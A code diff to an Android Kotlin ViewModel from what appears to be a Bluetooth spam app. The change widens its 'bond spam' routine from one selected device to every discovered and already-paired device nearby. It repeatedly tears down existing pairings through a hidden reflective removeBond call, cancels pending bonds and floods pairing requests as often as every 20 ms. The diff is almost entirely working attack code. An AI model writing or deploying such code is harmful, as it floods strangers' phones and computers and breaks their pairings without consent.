@@ -504,10 +504,11 @@ class SpamViewModel(private val application: Application) : AndroidViewModel(app
     private val _deviceName = MutableStateFlow("")
     val deviceName: StateFlow<String> = _deviceName
 
-    private val _sliderValue = MutableStateFlow(0f)
+    private val _sliderValue = MutableStateFlow(200f)
     val sliderValue: StateFlow<Float> = _sliderValue
 
     private var classicSpamRunnable: Runnable? = null
+    private var bondTargets: List<BluetoothDevice> = emptyList()
 
     private val _bleSpamStates = MutableStateFlow(mapOf("iPhone" to false, "Samsung" to false, "Windows" to false, "Xiaomi" to false))
     val bleSpamStates = _bleSpamStates.asStateFlow()
@@ -682,23 +683,55 @@ class SpamViewModel(private val application: Application) : AndroidViewModel(app
         if (!_hasPermissions.value || !_bluetoothEnabled.value || _selectedDevice.value == null) return
         if (ActivityCompat.checkSelfPermission(application, Manifest.permission.BLUETOOTH_CONNECT) != PackageManager.PERMISSION_GRANTED) return
 
-        _selectedDevice.value?.let { device ->
-            classicSpamRunnable = object : Runnable {
-                override fun run() {
-                    if (ActivityCompat.checkSelfPermission(application, Manifest.permission.BLUETOOTH_CONNECT) != PackageManager.PERMISSION_GRANTED) return
-                    device.createBond()
-                    handler.postDelayed(this, _sliderValue.value.toLong().coerceAtLeast(50))
+        // Bond spam floods every reachable target, not just the selected one: bonded devices get
+        // their bond torn down, unbonded ones are asked to pair again. `createBond()` returns
+        // immediately and the stack silently ignores a second request while one is pending, so
+        // the loop also cancels any stuck pending bond before retrying.
+        val reachable = buildList {
+            _selectedDevice.value?.let { add(it) }
+            addAll(_discoveredDevices.value.filter { it.address != _selectedDevice.value?.address })
+            runCatching {
+                bluetoothAdapter?.bondedDevices?.forEach { bonded ->
+                    if (none { it.address == bonded.address }) add(bonded)
                 }
             }
-            handler.post(classicSpamRunnable!!)
-            _isSpamming.value = true
         }
+        if (reachable.isEmpty()) return
+        bondTargets = reachable
+        classicSpamRunnable = object : Runnable {
+            override fun run() {
+                if (ActivityCompat.checkSelfPermission(application, Manifest.permission.BLUETOOTH_CONNECT) != PackageManager.PERMISSION_GRANTED) return
+                bondTargets.forEach { target ->
+                    runCatching {
+                        if (target.bondState == BluetoothDevice.BOND_BONDED) {
+                            removeBond(target)
+                        } else {
+                            // Clear a stuck pairing request before queueing a new one.
+                            if (target.bondState == BluetoothDevice.BOND_BONDING) {
+                                runCatching { target.javaClass.getMethod("cancelBondProcess").invoke(target) }
+                            }
+                            target.createBond()
+                        }
+                    }
+                }
+                handler.postDelayed(this, _sliderValue.value.toLong().coerceAtLeast(20))
+            }
+        }
+        handler.post(classicSpamRunnable!!)
+        _isSpamming.value = true
+    }
+
+    /** Hidden framework API, called reflectively because public SDK has no removeBond(). */
+    private fun removeBond(device: BluetoothDevice) {
+        runCatching { device.javaClass.getMethod("removeBond").invoke(device) }
     }
 
     fun stopSpam() {
         val pluginDecision = PluginBluetoothHooks.action("bluetooth.all.stop", JSONObject().put("active", _isSpamming.value))
         if (pluginDecision.cancelled || pluginDecision.handled) return
         classicSpamRunnable?.let { handler.removeCallbacks(it) }
+        classicSpamRunnable = null
+        bondTargets = emptyList()
         _isSpamming.value = false
     }
 
